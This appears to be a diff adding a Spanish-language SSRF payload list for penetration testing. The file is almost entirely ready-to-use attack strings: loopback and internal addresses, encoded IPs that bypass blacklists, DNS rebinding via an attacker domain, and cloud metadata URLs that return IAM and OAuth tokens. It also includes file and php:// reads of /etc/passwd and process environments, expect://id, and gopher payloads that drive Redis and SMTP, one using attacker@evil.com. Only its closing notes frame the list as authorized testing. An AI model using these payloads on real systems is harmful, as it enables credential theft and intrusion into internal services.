@@ -1,0 +1,104 @@
+# Payloads SSRF
+
+# === LOCALHOST / LOOPBACK ===
+http://127.0.0.1
+http://127.0.0.1:22
+http://127.0.0.1:80
+http://127.0.0.1:443
+http://127.0.0.1:3306    # MySQL
+http://127.0.0.1:5432    # PostgreSQL
+http://127.0.0.1:6379    # Redis
+http://127.0.0.1:11211   # Memcached
+http://127.0.0.1:9200    # Elasticsearch
+http://127.0.0.1:27017   # MongoDB
+http://localhost/admin
+http://[::1]
+http://[::1]:80
+
+# === BYPASS DE BLACKLIST ===
+http://0.0.0.0
+http://0
+http://127.1
+http://127.0.1
+http://0177.0.0.1            # octal
+http://2130706433            # decimal IP
+http://0x7f000001            # hex
+http://[0:0:0:0:0:ffff:127.0.0.1]
+http://[::ffff:7f00:1]
+http://①②⑦.⓪.⓪.①            # unicode
+http://127.0.0.1.nip.io      # DNS wildcard a 127.0.0.1
+http://localtest.me          # resuelve a 127.0.0.1
+http://customer1.app.localhost.my.company.127.0.0.1.nip.io
+http://spoofed.burpcollaborator.net
+
+# === DNS REBINDING ===
+http://7f000001.<atacante>.com
+# (servidor DNS alterna IP entre validación y request)
+
+# === REDES INTERNAS ===
+http://10.0.0.1
+http://172.16.0.1
+http://192.168.0.1
+http://169.254.169.254       # link-local AWS/Azure metadata
+http://169.254.170.2         # AWS ECS metadata
+
+# === CLOUD METADATA ===
+# AWS EC2 (IMDSv1):
+http://169.254.169.254/latest/meta-data/
+http://169.254.169.254/latest/meta-data/iam/security-credentials/
+http://169.254.169.254/latest/user-data
+
+# AWS ECS:
+http://169.254.170.2/v2/credentials/<task-role>
+
+# GCP:
+http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token
+# (header obligatorio: Metadata-Flavor: Google)
+
+# Azure:
+http://169.254.169.254/metadata/identity/oauth2/token?api-version=2018-02-01
+# (header obligatorio: Metadata: true)
+
+# Oracle Cloud:
+http://192.0.0.192/latest/meta-data/
+
+# DigitalOcean:
+http://169.254.169.254/metadata/v1/
+
+# Kubernetes:
+https://kubernetes.default.svc/api/v1/secrets
+
+# === WRAPPERS PHP ===
+file:///etc/passwd
+file:///c:/windows/win.ini
+file:///proc/self/environ
+file:///proc/self/cmdline
+file:///var/log/apache2/access.log
+php://filter/convert.base64-encode/resource=index.php
+php://filter/convert.base64-encode/resource=/etc/passwd
+data://text/plain;base64,PD9waHAgcGhwaW5mbygpOyA/Pg==
+phar://uploaded.jpg    # gadget chain potencial
+expect://id
+gopher://127.0.0.1:6379/_FLUSHALL%0d%0aCONFIG%20SET%20dir%20/var/www/html
+zip://uploaded.zip%23shell.php
+
+# === PROTOCOLOS ===
+gopher://127.0.0.1:25/_HELO%20localhost%0d%0aMAIL%20FROM:%3Cattacker@evil.com%3E   # SMTP exploit
+dict://127.0.0.1:11211/stat
+tftp://127.0.0.1/file
+
+# === CON CREDENCIALES URL ===
+http://user:pass@127.0.0.1/
+http://internal.local#@127.0.0.1/
+
+# === ESCAPING ===
+http://127.0.0.1\@google.com   # algunos parsers interpretan diferente
+http://127.0.0.1#@google.com
+http://google.com.127.0.0.1.nip.io
+http://google.com@127.0.0.1
+http://[email protected]   # email-like
+
+# Notas:
+# - Probar metadata services solo si el sistema declaró estar en AWS/GCP/Azure
+# - Confirmar SSRF con request a listener local controlado
+# - Si se obtienen credenciales cloud → STOP, hallazgo crítico, notificar inmediato
